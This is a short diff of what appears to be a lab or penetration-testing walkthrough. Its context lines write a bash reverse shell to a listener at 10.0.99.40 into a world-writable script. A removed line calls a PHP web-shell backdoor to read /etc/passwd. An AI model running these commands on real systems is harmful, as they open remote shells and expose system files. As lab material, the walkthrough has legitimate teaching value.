@@ -56,10 +56,6 @@ exit
 
 echo '/bin/bash -i >& /dev/tcp/10.0.99.40/4449 0>&1' > sarah-script.sh
 chmod 777 sarah-script.sh
-^C (to. exit)
-
-
-curl 'http://10.0.5.25/upload/sarah-backdoor4.php?cmd=cat+/etc/passwd'
 
 ```
 * Again, open two terminal windows
